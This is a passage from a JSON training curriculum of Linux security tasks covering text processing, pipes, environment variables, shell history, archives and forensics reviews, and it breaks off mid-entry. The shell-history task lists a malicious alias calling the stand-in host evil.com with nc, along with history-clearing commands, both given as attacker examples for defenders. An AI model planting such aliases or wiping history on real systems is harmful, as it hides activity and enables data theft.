@@ -1,0 +1,747 @@
+[
+  {
+    "task_id": "foundation_031",
+    "concept_id": "text_processing",
+    "phase": 1,
+    "domain": "Foundation",
+    "sequence_number": 31,
+    "title": "Text Processing with cut, sort, uniq",
+    "what": "Use `cut`, `sort`, and `uniq` to extract and analyze data from text files. These are your data extraction tools for log analysis and security investigations.",
+    "why": "Logs and config files are columnar data. Extracting the right column, sorting it, finding unique values - that's how you turn raw data into security insights. Counting failed logins by IP requires exactly these tools.",
+    "when": "Analyzing logs to find top attackers. Extracting specific fields from /etc/passwd. Counting events by type. Building summary reports. Daily SOC work. Every audit involves this.",
+    "core_principle": "Data Extraction - Raw data is noise. Extracted, sorted, counted data is signal.",
+    "career_relevance": {
+      "cloud_security": "CloudTrail log analysis, S3 access log parsing - exact same toolset and patterns.",
+      "security_engineer": "Daily: 'top 10 IPs hitting our login page' = cut + sort + uniq + sort + head. Constantly.",
+      "devsecops": "Log aggregation, metric extraction - same patterns scaled up to Splunk/ELK."
+    },
+    "instruction": "Practice text extraction:\n1. Extract usernames: `cut -d: -f1 /etc/passwd | head -10`\n2. Extract user shells: `cut -d: -f7 /etc/passwd | sort | uniq -c | sort -rn`\n3. Count groups: `cut -d: -f1 /etc/group | wc -l`\n4. Find duplicates: `cut -d: -f3 /etc/passwd | sort | uniq -d` (duplicate UIDs - should be empty!)\n5. Top login shells: `cut -d: -f7 /etc/passwd | sort | uniq -c | sort -rn | head -5`\n6. Failed login IPs (if available): `sudo grep 'Failed' /var/log/auth.log 2>/dev/null | grep -oE 'from [0-9.]+' | sort | uniq -c | sort -rn | head -5`",
+    "command_hint": "cut -d: -f1 /etc/passwd | sort | head -10",
+    "filesystem_paths": [
+      {
+        "path": "/etc/passwd",
+        "purpose": "Colon-delimited user data - perfect for cut",
+        "security_significance": "Extracting fields here for security analysis (UIDs, shells, etc.)",
+        "is_critical": true
+      },
+      {
+        "path": "/var/log/auth.log",
+        "purpose": "Authentication log - source for extraction",
+        "security_significance": "Extract IPs, usernames, timestamps for threat analysis",
+        "is_critical": true
+      }
+    ],
+    "security_implications": [
+      "Duplicate UIDs found via `uniq -d` = security violation",
+      "Sorted IP counts reveal brute force sources",
+      "Unique shell types may reveal unauthorized accounts",
+      "uniq requires sorted input - common pitfall"
+    ],
+    "common_mistakes": [
+      "Forgetting `uniq` only deduplicates ADJACENT lines (sort first!)",
+      "Using wrong delimiter with `-d` (colon for passwd, space for logs)",
+      "Missing the field number (cut -f1 vs -f2)",
+      "Not using `sort -rn` for numeric reverse sort (top counts)"
+    ],
+    "industry_standards": [
+      "NIST 800-92: Log analysis requires data extraction",
+      "PCI-DSS 10.6: Review logs (extraction enables review)",
+      "SANS log analysis methodology - extraction is step 1"
+    ],
+    "verification_command": "cut -d: -f1 /etc/passwd | wc -l",
+    "expected_output": "Number of users in /etc/passwd",
+    "hints": [
+      "cut -d[delimiter] -f[field] is the basic syntax",
+      "Pattern: `cmd | sort | uniq -c | sort -rn | head` for 'top N' analysis",
+      "`uniq -d` (only duplicates), `uniq -u` (only unique), `uniq -c` (with counts)"
+    ],
+    "next_steps": [
+      "Task 032: Redirection and pipes deep dive",
+      "Task 051: Log analysis at scale",
+      "Task 175: Build security analysis scripts"
+    ],
+    "difficulty": 2,
+    "time_goal_minutes": 7,
+    "exposure_type": "first_exposure",
+    "prerequisites": ["foundation_016"],
+    "wsl_compatible": true,
+    "wsl_notes": "All text processing tools work fully in WSL."
+  },
+  {
+    "task_id": "foundation_032",
+    "concept_id": "redirection_and_pipes",
+    "phase": 1,
+    "domain": "Foundation",
+    "sequence_number": 32,
+    "title": "Redirection and Pipes - Composing Commands",
+    "what": "Master shell redirection (`>`, `>>`, `<`, `2>`, `&>`) and pipes (`|`). Send output to files, append to logs, suppress errors, chain commands together.",
+    "why": "Composition is Linux's superpower. Single commands solve simple problems; piped/redirected commands solve complex ones. Every security script chains commands. Every log capture uses redirection. This is the glue that makes Linux powerful.",
+    "when": "Capturing command output for documentation. Building audit reports. Suppressing noisy errors. Logging script output. Composing investigation pipelines. Every shell script ever written.",
+    "core_principle": "Stream Composition - Output of one command becomes input of next. Build complex from simple.",
+    "career_relevance": {
+      "cloud_security": "Cloud CLI tools (aws, gcloud, az) all use these same patterns. Same shell skills, cloud APIs.",
+      "security_engineer": "Investigation pipelines are exactly this. Daily activity composing 5-10 commands together.",
+      "devsecops": "Every CI/CD script uses redirection (logging) and pipes (composition). Fundamental skill."
+    },
+    "instruction": "Master redirection and pipes:\n1. Send output to file: `ls /etc > /tmp/etc_listing.txt && head /tmp/etc_listing.txt`\n2. Append (don't overwrite): `date >> /tmp/etc_listing.txt && tail /tmp/etc_listing.txt`\n3. Suppress errors: `find / -name passwd 2>/dev/null | head -5`\n4. Capture errors separately: `find / -name passwd 2>errors.log | head -3; head errors.log`\n5. Combine stdout+stderr: `find / -name passwd &> /tmp/all_output.txt`\n6. Pipeline: `ps aux | sort -k 4 -rn | head -5` (top 5 memory users)\n7. Tee (both file AND screen): `date | tee /tmp/timestamp.txt`\n8. Cleanup: `rm -f /tmp/etc_listing.txt /tmp/all_output.txt /tmp/timestamp.txt errors.log`",
+    "command_hint": "ps aux | sort -k 4 -rn | head -5",
+    "filesystem_paths": [
+      {
+        "path": "/dev/null",
+        "purpose": "Bit bucket - discards all output",
+        "security_significance": "Used to suppress errors. Also: redirecting to /dev/null can hide malicious activity.",
+        "is_critical": false
+      },
+      {
+        "path": "/dev/stdin",
+        "purpose": "Standard input stream",
+        "security_significance": "Some attacks involve manipulating input streams",
+        "is_critical": false
+      },
+      {
+        "path": "/dev/stderr",
+        "purpose": "Standard error stream",
+        "security_significance": "Errors often reveal information - capture or suppress carefully",
+        "is_critical": false
+      }
+    ],
+    "security_implications": [
+      "Redirecting to /dev/null can hide errors that indicate attacks",
+      "Append (>>) vs overwrite (>) - choosing wrong loses data",
+      "Pipes don't preserve exit codes naturally - check $PIPESTATUS",
+      "Sensitive output should never go to world-readable files"
+    ],
+    "common_mistakes": [
+      "Using > when meant >> (destroys existing file!)",
+      "Forgetting that 2> is for errors, > is for normal output",
+      "Not knowing about &> for both streams",
+      "Piping to commands that don't read stdin (head, less work; some don't)"
+    ],
+    "industry_standards": [
+      "POSIX standard for shell redirection",
+      "Bash manual: Section 3.6 Redirections",
+      "Secure shell scripting practices: explicit error handling"
+    ],
+    "verification_command": "echo 'test' > /tmp/redir_test && cat /tmp/redir_test && rm /tmp/redir_test",
+    "expected_output": "test",
+    "hints": [
+      "File descriptors: 0=stdin, 1=stdout, 2=stderr",
+      "`>` overwrites, `>>` appends - VERY important distinction",
+      "`tee` is for when you want to see output AND save it"
+    ],
+    "next_steps": [
+      "Task 033: Environment variables",
+      "Task 060: Shell scripting basics",
+      "Task 175: Security automation scripts"
+    ],
+    "difficulty": 2,
+    "time_goal_minutes": 8,
+    "exposure_type": "first_exposure",
+    "prerequisites": ["foundation_016"],
+    "wsl_compatible": true,
+    "wsl_notes": "All redirection and piping works identically in WSL."
+  },
+  {
+    "task_id": "foundation_033",
+    "concept_id": "environment_variables",
+    "phase": 1,
+    "domain": "Foundation",
+    "sequence_number": 33,
+    "title": "Environment Variables and Shell Configuration",
+    "what": "View, set, and use environment variables. Understand PATH, HOME, USER, and other important variables. Learn the security implications of environment variables.",
+    "why": "Environment variables control how programs behave. PATH determines which command runs (huge security implication). Credentials often live in env vars (and shouldn't). Understanding environments is fundamental to security context.",
+    "when": "Debugging 'command not found' errors. Setting up applications. Investigating PATH hijacking attacks. Securing CI/CD pipelines. Understanding service contexts. Reading config files that reference env vars.",
+    "core_principle": "Context Awareness - Programs run in environments. The environment shapes behavior. Secure the environment.",
+    "career_relevance": {
+      "cloud_security": "Cloud credentials in env vars (AWS_ACCESS_KEY) - common attack target. Securing env vars is daily work.",
+      "security_engineer": "PATH hijacking attacks, environment manipulation - need understanding to defend. Common interview topic.",
+      "devsecops": "CI/CD pipelines pass secrets via env vars. Securing pipelines = securing env var handling."
+    },
+    "instruction": "Explore environment variables:\n1. Show all environment: `env | head -10`\n2. Show specific: `echo $USER`, `echo $HOME`, `echo $PATH`\n3. Show shell variables: `set | head -20` (different from env!)\n4. PATH analysis: `echo $PATH | tr ':' '\\n'`\n5. Set a variable (current shell only): `MY_VAR='hello' && echo $MY_VAR`\n6. Export (children inherit): `export MY_VAR='world' && bash -c 'echo $MY_VAR'`\n7. Persistent env vars: `cat ~/.bashrc | head -20` (or .profile)\n8. CAUTION: Never put secrets in shell history or scripts",
+    "command_hint": "env | head -10 && echo $PATH | tr ':' '\\n'",
+    "filesystem_paths": [
+      {
+        "path": "~/.bashrc",
+        "purpose": "Bash configuration loaded on interactive shell start",
+        "security_significance": "Modified by attackers for persistence. Audit regularly.",
+        "is_critical": true
+      },
+      {
+        "path": "~/.profile",
+        "purpose": "Login shell configuration",
+        "security_significance": "Loaded on login - persistence target",
+        "is_critical": true
+      },
+      {
+        "path": "/etc/environment",
+        "purpose": "System-wide environment variables",
+        "security_significance": "Variables here affect all users",
+        "is_critical": true
+      },
+      {
+        "path": "/etc/profile",
+        "purpose": "System-wide login shell config",
+        "security_significance": "Modifications affect all users",
+        "is_critical": true
+      }
+    ],
+    "security_implications": [
+      "PATH hijacking: malicious dir prepended to PATH = attacker's commands run instead of real ones",
+      "Secrets in env vars: visible via `cat /proc/[PID]/environ` to other root processes",
+      "Setting LD_PRELOAD can hijack library calls (preload attack)",
+      "Hidden env modifications in .bashrc/.profile = common persistence technique"
+    ],
+    "common_mistakes": [
+      "Confusing shell variables with env vars (env is exported subset)",
+      "Putting passwords in env vars in shell history",
+      "Modifying PATH carelessly (security risk if . is added)",
+      "Not understanding $PATH order matters (first match wins)"
+    ],
+    "industry_standards": [
+      "OWASP A07:2021 - Identification and Authentication Failures (often involves env)",
+      "MITRE ATT&CK T1574.007: Path Interception by PATH Environment Variable",
+      "CIS Benchmark 6.2.4: Ensure no duplicate user names exist (similar checking)"
+    ],
+    "verification_command": "echo $USER && echo $HOME",
+    "expected_output": "Your username and home directory",
+    "hints": [
+      "$VAR or ${VAR} accesses the variable",
+      "`export` makes variable available to child processes",
+      "Look in ~/.bashrc and ~/.profile for persistent settings"
+    ],
+    "next_steps": [
+      "Task 034: Command history and aliases",
+      "Task 045: Service account security",
+      "Task 080: Secrets management"
+    ],
+    "difficulty": 2,
+    "time_goal_minutes": 7,
+    "exposure_type": "first_exposure",
+    "prerequisites": ["foundation_002"],
+    "wsl_compatible": true,
+    "wsl_notes": "Environment variables work identically in WSL. WSL has some special ones (like WSL_DISTRO_NAME)."
+  },
+  {
+    "task_id": "foundation_034",
+    "concept_id": "shell_basics",
+    "phase": 1,
+    "domain": "Foundation",
+    "sequence_number": 34,
+    "title": "Command History and Aliases",
+    "what": "Use shell history effectively (`history`, Ctrl+R search). Create useful aliases. Understand the security implications of bash history and how attackers abuse aliases.",
+    "why": "History is both your friend (recall what you did) and a security concern (logs everything, including accidental passwords). Aliases speed your work but can be hijacked. Both are exploited by attackers - understand them defensively.",
+    "when": "Recalling past commands. Building muscle memory through aliases. Investigating user activity (their history). Securing systems (clean history of sensitive ops). Onboarding new shells.",
+    "core_principle": "Historical Awareness - Past actions inform present investigations. History is evidence; protect or sanitize accordingly.",
+    "career_relevance": {
+      "cloud_security": "Cloud shell history (AWS CloudShell, Azure Cloud Shell) - same concerns. Sensitive commands logged.",
+      "security_engineer": "Examining user .bash_history is standard incident response. Common forensic source.",
+      "devsecops": "CI/CD logs are persistent history. Same risks - secrets in logs. Same patterns of defense."
+    },
+    "instruction": "Practice with history and aliases:\n1. Show recent commands: `history | tail -20`\n2. Run command N from history: `!N` (replace N with actual number)\n3. Search history (Ctrl+R): try pressing Ctrl+R and typing 'ls'\n4. Re-run last command: `!!`\n5. View existing aliases: `alias`\n6. Create useful alias: `alias ll='ls -lah'` then `ll`\n7. View history file: `tail -10 ~/.bash_history`\n8. NOTE: history can be cleared with `history -c` and `> ~/.bash_history` (attackers do this)",
+    "command_hint": "history | tail -10 && alias",
+    "filesystem_paths": [
+      {
+        "path": "~/.bash_history",
+        "purpose": "Stores commands typed in bash",
+        "security_significance": "FORENSIC GOLD - user activity record. Also security risk if contains secrets.",
+        "is_critical": true
+      },
+      {
+        "path": "~/.zsh_history",
+        "purpose": "Same for zsh shell",
+        "security_significance": "Same forensic value",
+        "is_critical": true
+      },
+      {
+        "path": "~/.bashrc",
+        "purpose": "Where aliases are typically defined",
+        "security_significance": "Malicious aliases here = persistent attack (alias ssh=...)",
+        "is_critical": true
+      }
+    ],
+    "security_implications": [
+      "Cleared history (~/.bash_history empty/short) on shared system = suspicious",
+      "Malicious aliases redirect commands (alias ls='ls; nc evil.com')",
+      "Passwords in history (typed instead of via prompt) - security failure",
+      "HISTSIZE=0 in .bashrc = trying to hide activity"
+    ],
+    "common_mistakes": [
+      "Using `mysql -p password123` instead of prompting (password in history!)",
+      "Not checking aliases when troubleshooting (alias rm='rm -i' surprises you)",
+      "Trusting `history -c` to actually delete (file may still contain data)",
+      "Missing the `&&` in compound aliases (only first command aliased)"
+    ],
+    "industry_standards": [
+      "MITRE ATT&CK T1070.003: Clear Command History (attacker technique)",
+      "PCI-DSS 10.5: Secure audit trails (history is part of audit)",
+      "CIS Benchmark: Configure history file properly"
+    ],
+    "verification_command": "history | tail -3",
+    "expected_output": "Last 3 commands you typed",
+    "hints": [
+      "Ctrl+R is incremental search - very fast for recalling commands",
+      "`!$` = last argument of previous command (useful!)",
+      "Set `HISTCONTROL=ignoreboth` in .bashrc to skip duplicates and space-prefixed commands"
+    ],
+    "next_steps": [
+      "Task 035: Archives and compression",
+      "Task 056: User behavior analysis (uses history)",
+      "Task 095: Forensic timeline reconstruction"
+    ],
+    "difficulty": 1,
+    "time_goal_minutes": 5,
+    "exposure_type": "first_exposure",
+    "prerequisites": ["foundation_033"],
+    "wsl_compatible": true,
+    "wsl_notes": "History works fully in WSL. .bash_history persists between sessions."
+  },
+  {
+    "task_id": "foundation_035",
+    "concept_id": "archives_compression",
+    "phase": 1,
+    "domain": "Foundation",
+    "sequence_number": 35,
+    "title": "Archives and Compression",
+    "what": "Create and extract archives with `tar`, `gzip`, `zip`. Understand the security implications - archives can hide malicious content, compress evidence, transfer stolen data.",
+    "why": "Archives are everywhere: log rotation, backups, package distribution, malware delivery. Knowing how to handle them is essential. Compressed files are also how attackers exfiltrate data quietly.",
+    "when": "Examining backups. Investigating suspicious .tar.gz files. Collecting forensic evidence (compress for transport). Reading rotated logs (.gz). Analyzing software packages. Every Linux operation eventually involves archives.",
+    "core_principle": "Container Awareness - Archives are containers. Knowing what's inside without trusting the source matters.",
+    "career_relevance": {
+      "cloud_security": "Cloud backups are archives. Snapshots are archives. Same skills, cloud orchestration.",
+      "security_engineer": "Malware delivery uses archives. Forensic evidence collection uses archives. Daily work.",
+      "devsecops": "Container images are archives. Pipeline artifacts are archives. Distribution = archives."
+    },
+    "instruction": "Practice archive operations safely:\n1. Create test directory: `mkdir ~/archive_test && cd ~/archive_test`\n2. Add some content: `echo 'data1' > file1.txt && echo 'data2' > file2.txt`\n3. Create archive: `tar -czf myarchive.tar.gz file1.txt file2.txt`\n4. View archive contents (without extracting!): `tar -tzf myarchive.tar.gz`\n5. Extract: `mkdir extracted && tar -xzf myarchive.tar.gz -C extracted && ls extracted`\n6. View compressed log: `zcat /var/log/syslog.1.gz 2>/dev/null | head -5 || echo 'no rotated logs'`\n7. Cleanup: `cd ~ && rm -rf ~/archive_test`",
+    "command_hint": "tar -czf /tmp/test.tar.gz /etc/hostname && tar -tzf /tmp/test.tar.gz && rm /tmp/test.tar.gz",
+    "filesystem_paths": [
+      {
+        "path": "/var/log/",
+        "purpose": "Contains rotated logs (.gz files)",
+        "security_significance": "Old security events here - extract for investigation",
+        "is_critical": true
+      },
+      {
+        "path": "/tmp",
+        "purpose": "Common archive staging area",
+        "security_significance": "Malware often packed/unpacked here - audit for unexpected archives",
+        "is_critical": true
+      }
+    ],
+    "security_implications": [
+      "Tar can preserve absolute paths (-P flag) - extract overwrites system files",
+      "Zip files can contain symlinks to escape extraction directory (Zip Slip)",
+      "Compressed archives hide content from naive scanners",
+      "Backup archives contain everything - protect them like crown jewels"
+    ],
+    "common_mistakes": [
+      "Memorizing flags wrong: `c` create, `x` extract, `t` test (list), `z` gzip, `f` file",
+      "Extracting untrusted archives without examining first (`-t` to list)",
+      "Forgetting `-C` to specify extraction directory",
+      "Using cp -r when tar would preserve permissions properly"
+    ],
+    "industry_standards": [
+      "OWASP: Beware of 'Zip Slip' vulnerability in archive extraction",
+      "NIST 800-88: Media Sanitization - includes archive handling",
+      "Backup security standards: Encrypt archives at rest"
+    ],
+    "verification_command": "echo 'test' | gzip | gunzip",
+    "expected_output": "test",
+    "hints": [
+      "tar memnonic: 'czf' = create gzipped file, 'xzf' = extract gzipped file",
+      "ALWAYS use `-t` to list before extracting untrusted archives",
+      "`zcat`, `zless`, `zgrep` work on gzipped files without extracting"
+    ],
+    "next_steps": [
+      "Task 036: Review - Permissions and ownership",
+      "Task 040: Final Phase 1 review",
+      "Task 091: Forensic evidence preservation"
+    ],
+    "difficulty": 2,
+    "time_goal_minutes": 6,
+    "exposure_type": "first_exposure",
+    "prerequisites": ["foundation_002"],
+    "wsl_compatible": true,
+    "wsl_notes": "Archive operations work fully in WSL. Be careful with archives crossing Linux↔Windows filesystem boundaries."
+  },
+  {
+    "task_id": "foundation_036",
+    "concept_id": "file_permissions",
+    "phase": 1,
+    "domain": "Foundation",
+    "sequence_number": 36,
+    "title": "Medium Review: Permissions Forensics",
+    "what": "Apply permission knowledge to a forensic scenario: audit a directory for security issues. Find overly permissive files, unexpected ownership, and missing permissions.",
+    "why": "Permission audits are weekly minimum work in security. After 36 tasks, this skill should feel automatic. This review confirms you can apply (not just recall) permission concepts.",
+    "when": "Compliance audits. CIS benchmark verification. Post-incident hardening. Onboarding new servers. Regular weekly hardening checks.",
+    "core_principle": "Continuous Audit - Permissions drift over time. Regular auditing catches drift before it becomes vulnerability.",
+    "career_relevance": {
+      "cloud_security": "Cloud IAM audits are continuous. Same audit mindset, different scale.",
+      "security_engineer": "Weekly permission audits across systems. Standard responsibility.",
+      "devsecops": "Container security scans include permission audits. CI/CD integrates this."
+    },
+    "instruction": "Permission forensics exercise:\n1. Find world-writable files (CRITICAL): `find /tmp -type f -perm -002 2>/dev/null | head -5`\n2. Find SUID files: `find /usr -perm -4000 -type f 2>/dev/null | head -5`\n3. Find SGID files: `find /usr -perm -2000 -type f 2>/dev/null | head -5`\n4. Find no-owner files (orphaned): `find /etc -nouser 2>/dev/null | head -5`\n5. Find files with most permissive (777): `find / -perm 777 2>/dev/null | head -5`\n6. Check critical file permissions: `stat -c '%a %n' /etc/passwd /etc/shadow /etc/group`\n7. Verify expected: passwd=644, shadow=640 or stricter, group=644",
+    "command_hint": "stat -c '%a %n' /etc/passwd /etc/shadow",
+    "filesystem_paths": [
+      {
+        "path": "/etc/passwd",
+        "purpose": "Should be 644 (world-readable, root-writable)",
+        "security_significance": "Wrong permissions = security violation",
+        "is_critical": true
+      },
+      {
+        "path": "/etc/shadow",
+        "purpose": "Should be 640 or 600 (root-only)",
+        "security_significance": "World-readable shadow = password hashes exposed",
+        "is_critical": true
+      },
+      {
+        "path": "/usr/bin/sudo",
+        "purpose": "Has SUID bit set (-rwsr-xr-x)",
+        "security_significance": "Critical SUID program - must be intact",
+        "is_critical": true
+      }
+    ],
+    "security_implications": [
+      "World-writable files are immediate critical findings",
+      "Unexpected SUID files = potential privilege escalation",
+      "Orphaned files (no owner) = orphaned accounts (audit gap)",
+      "777 permissions are almost always wrong"
+    ],
+    "common_mistakes": [
+      "Not running with sudo (misses files only root can see)",
+      "Forgetting that SUID is dangerous, not just 'odd'",
+      "Missing the difference between -perm -002 (any with world write) vs -perm 002 (exactly)",
+      "Skipping the verification step - assuming, not confirming"
+    ],
+    "industry_standards": [
+      "CIS Benchmark 6.1.10: Ensure no world-writable files",
+      "CIS Benchmark 6.1.11: Ensure no unowned files",
+      "CIS Benchmark 6.1.13: Audit SUID/SGID executables",
+      "PCI-DSS 7.1: Restrict access by job function"
+    ],
+    "verification_command": "stat -c '%a %n' /etc/passwd",
+    "expected_output": "644 /etc/passwd (or similar)",
+    "hints": [
+      "`stat -c '%a %n'` gives octal permissions and filename",
+      "find with `-perm -XXXX` (with dash) means 'at least these bits set'",
+      "find with `-perm XXXX` (no dash) means 'exactly these bits'"
+    ],
+    "next_steps": [
+      "Task 037: Process review",
+      "Task 041: Phase 2 - IAM begins!",
+      "Task 145: CIS benchmark deep dive"
+    ],
+    "difficulty": 3,
+    "time_goal_minutes": 10,
+    "exposure_type": "medium_review",
+    "prerequisites": ["foundation_006", "foundation_015", "foundation_025"],
+    "wsl_compatible": true,
+    "wsl_notes": "Permission audits work in WSL. /usr/bin/sudo may not have SUID in some WSL setups - that's a configuration difference, not a bug."
+  },
+  {
+    "task_id": "foundation_037",
+    "concept_id": "process_management",
+    "phase": 1,
+    "domain": "Foundation",
+    "sequence_number": 37,
+    "title": "Medium Review: Process Forensics",
+    "what": "Combine process knowledge with /proc filesystem exploration. Investigate process attributes including open files, environment, and network connections.",
+    "why": "Real process forensics goes beyond `ps`. /proc reveals what attackers try to hide. After 37 tasks, you should be reading /proc fluently. This is interview-level forensics skill.",
+    "when": "Malware investigation. Verifying suspicious processes. Memory forensics preparation. Detecting rootkits (cross-check ps with /proc). Performance investigation.",
+    "core_principle": "Trust But Verify - Don't trust ps. Cross-check with /proc. Rootkits hide from ps but not from /proc.",
+    "career_relevance": {
+      "cloud_security": "EDR tools use kernel data (similar to /proc). Understanding this = understanding EDR.",
+      "security_engineer": "Senior IR work always uses /proc. This is differentiator skill.",
+      "devsecops": "Container debugging often requires /proc inspection. Same skills apply."
+    },
+    "instruction": "Process forensics with /proc:\n1. List all PIDs from /proc: `ls /proc | grep -E '^[0-9]+' | head -10`\n2. Cross-check with ps: `ps -e -o pid | tail -n +2 | head -10`\n3. Inspect your shell process: `MYPID=$$ && echo \"My shell PID: $MYPID\"`\n4. View its command line: `cat /proc/$MYPID/cmdline | tr '\\0' ' '; echo`\n5. View its environment: `cat /proc/$MYPID/environ | tr '\\0' '\\n' | head -10`\n6. View open files (need permissions): `ls /proc/$MYPID/fd/ 2>/dev/null | head -5`\n7. View status: `cat /proc/$MYPID/status | head -10`\n8. View binary path: `ls -la /proc/$MYPID/exe`",
+    "command_hint": "MYPID=$$ && cat /proc/$MYPID/cmdline | tr '\\0' ' '; echo",
+    "filesystem_paths": [
+      {
+        "path": "/proc/[PID]/cmdline",
+        "purpose": "Process command line (null-separated args)",
+        "security_significance": "Exact command including arguments - cannot be spoofed easily",
+        "is_critical": true
+      },
+      {
+        "path": "/proc/[PID]/environ",
+        "purpose": "Process environment variables",
+        "security_significance": "May contain credentials, useful in forensics",
+        "is_critical": true
+      },
+      {
+        "path": "/proc/[PID]/fd/",
+        "purpose": "Open file descriptors (network, files, pipes)",
+        "security_significance": "Shows what the process is connected to RIGHT NOW",
+        "is_critical": true
+      },
+      {
+        "path": "/proc/[PID]/maps",
+        "purpose": "Memory mappings",
+        "security_significance": "Shows loaded libraries - detect library hijacking",
+        "is_critical": true
+      },
+      {
+        "path": "/proc/[PID]/status",
+        "purpose": "Human-readable process info",
+        "security_significance": "UID, capabilities, parent process - rich forensic data",
+        "is_critical": true
+      }
+    ],
+    "security_implications": [
+      "ps lies (rootkits hide). /proc rarely lies. Cross-check!",
+      "/proc/[PID]/exe shows TRUE binary even if process renamed",
+      "Discrepancies between ps and /proc = rootkit indicator",
+      "Open files in /proc/[PID]/fd reveal what process is doing"
+    ],
+    "common_mistakes": [
+      "Trusting ps output without verification",
+      "Forgetting that cmdline uses null bytes (need `tr '\\0' ' '`)",
+      "Not checking process owner via /proc/[PID]/status",
+      "Missing that some /proc files need root to read"
+    ],
+    "industry_standards": [
+      "MITRE ATT&CK T1014: Rootkit (defenders use /proc to detect)",
+      "SANS FOR508: Advanced Incident Response uses /proc",
+      "Linux Memory Forensics: /proc is starting point"
+    ],
+    "verification_command": "cat /proc/self/status | head -3",
+    "expected_output": "Name, Umask, State of current shell process",
+    "hints": [
+      "$$ is current shell's PID",
+      "/proc/self is shortcut for /proc/[current PID]",
+      "Always cross-check between ps and /proc for suspicious processes"
+    ],
+    "next_steps": [
+      "Task 038: Network review",
+      "Task 041: Phase 2 - IAM begins",
+      "Task 195: Advanced forensics"
+    ],
+    "difficulty": 3,
+    "time_goal_minutes": 10,
+    "exposure_type": "medium_review",
+    "prerequisites": ["foundation_010", "foundation_026"],
+    "wsl_compatible": true,
+    "wsl_notes": "/proc filesystem works fully in WSL2. Some /proc/[PID] files may need root access for processes you don't own."
+  },
+  {
+    "task_id": "foundation_038",
+    "concept_id": "network_basics",
+    "phase": 1,
+    "domain": "Foundation",
+    "sequence_number": 38,
+    "title": "Medium Review: Network Investigation",
+    "what": "Conduct a network security assessment of your system: enumerate exposed services, identify connections, check for suspicious network activity.",
+    "why": "Network exposure determines attack surface. Regular network audits catch unauthorized services. After 38 tasks, network investigation should feel routine.",
+    "when": "Weekly network audits. After service changes. Incident response (was network used?). Compliance assessments. Pre-deployment validation.",
+    "core_principle": "Complete Visibility - Both listening services AND active connections matter. See both halves of the picture.",
+    "career_relevance": {
+      "cloud_security": "Cloud network audits, security group reviews use exact same mindset. Critical skill.",
+      "security_engineer": "Network investigation is core to threat hunting. Daily activity.",
+      "devsecops": "Container network audits, service mesh inspection - same fundamentals."
+    },
+    "instruction": "Complete network security assessment:\n1. List all listening TCP ports: `ss -tln`\n2. List all listening UDP ports: `ss -uln`\n3. Listening services with process info: `sudo ss -tlnp 2>/dev/null | head -10`\n4. Active outbound connections: `ss -tn state established | head -10`\n5. Check for services on 0.0.0.0 (publicly bound): `ss -tln | grep '0.0.0.0'`\n6. Check connections by destination: `ss -tn state established | awk '{print $5}' | cut -d: -f1 | sort | uniq -c | sort -rn | head -5`\n7. Compare interfaces: `ip -br addr`\n8. Summary question: How many services exposed externally? Any unexpected?",
+    "command_hint": "ss -tln | grep LISTEN | head -10",
+    "filesystem_paths": [
+      {
+        "path": "/proc/net/tcp",
+        "purpose": "Raw TCP connection data",
+        "security_significance": "Source for tools - can also detect hidden connections",
+        "is_critical": true
+      },
+      {
+        "path": "/proc/net/udp",
+        "purpose": "Raw UDP connection data",
+        "security_significance": "UDP often overlooked - audit specifically",
+        "is_critical": true
+      }
+    ],
+    "security_implications": [
+      "Services on 0.0.0.0 = exposed to all networks (audit each one)",
+      "Established connections to unknown IPs = potential exfiltration",
+      "UDP services often forgotten in audits but equally exposed",
+      "Listening services without expected processes = potential backdoor"
+    ],
+    "common_mistakes": [
+      "Only checking TCP, ignoring UDP",
+      "Not running with sudo (misses process information)",
+      "Confusing listening (waiting) with established (active connection)",
+      "Missing the binding address - 127.0.0.1 vs 0.0.0.0 is huge difference"
+    ],
+    "industry_standards": [
+      "NIST 800-115: Security testing - network enumeration",
+      "CIS Benchmark Section 3: Network Configuration",
+      "MITRE ATT&CK T1049: System Network Connections Discovery"
+    ],
+    "verification_command": "ss -tln | grep -c LISTEN",
+    "expected_output": "Number of listening services",
+    "hints": [
+      "0.0.0.0 = bound to all interfaces (public)",
+      "127.0.0.1 = bound to localhost only (internal)",
+      "Compare regular audits over time - notice changes"
+    ],
+    "next_steps": [
+      "Task 039: Long review consolidation",
+      "Task 081: Phase 3 - Network Security",
+      "Task 095: Network forensics"
+    ],
+    "difficulty": 2,
+    "time_goal_minutes": 8,
+    "exposure_type": "medium_review",
+    "prerequisites": ["foundation_027", "foundation_028", "foundation_029"],
+    "wsl_compatible": true,
+    "wsl_notes": "Network commands work in WSL2 but you may see fewer services than a typical server."
+  },
+  {
+    "task_id": "foundation_039",
+    "concept_id": "log_analysis",
+    "phase": 1,
+    "domain": "Foundation",
+    "sequence_number": 39,
+    "title": "Medium Review: Log Analysis Pipeline",
+    "what": "Build a complete log analysis pipeline using cut, sort, uniq, grep, and pipes. Extract security intelligence from system logs.",
+    "why": "Log analysis IS security operations. After 39 tasks, you should chain these tools fluently. This is the pipeline you'll write daily in security roles.",
+    "when": "Every. Single. Day. SOC analysis. Incident response. Threat hunting. Compliance. Audits. Forensics. ALL of professional security operations.",
+    "core_principle": "Pipeline Thinking - Complex analysis = simple tools chained together. Each tool does ONE thing well.",
+    "career_relevance": {
+      "cloud_security": "Cloud logs (CloudTrail, etc.) processed identically. Same pipeline thinking.",
+      "security_engineer": "SIEM queries are essentially these pipelines. Writing detection rules = writing pipelines.",
+      "devsecops": "Log aggregation pipelines, alerting rules - same pattern at scale."
+    },
+    "instruction": "Build complete analysis pipelines:\n1. Top users by process count: `ps -e -o user= | sort | uniq -c | sort -rn | head -5`\n2. Find log file with most lines: `for f in /var/log/*.log; do echo \"$(wc -l < $f 2>/dev/null) $f\"; done 2>/dev/null | sort -rn | head -5`\n3. Authentication events summary (if avail): `sudo grep -h 'Failed\\|Accepted' /var/log/auth.log 2>/dev/null | awk '{print $1, $2, $3}' | head -10`\n4. Service status summary: `systemctl list-units --type=service --no-pager 2>/dev/null | grep -E 'failed|active' | head -10`\n5. Open ports summary: `ss -tln | tail -n +2 | awk '{print $4}' | rev | cut -d: -f1 | rev | sort -n | uniq -c | head -10`\n6. Disk usage hotspots: `du -h /var 2>/dev/null | sort -rh | head -5`\n7. Recently modified system configs: `find /etc -type f -mtime -30 2>/dev/null | head -10`",
+    "command_hint": "ps -e -o user= | sort | uniq -c | sort -rn | head -5",
+    "filesystem_paths": [
+      {
+        "path": "/var/log/",
+        "purpose": "Source of log data",
+        "security_significance": "Primary security data source",
+        "is_critical": true
+      },
+      {
+        "path": "/etc/",
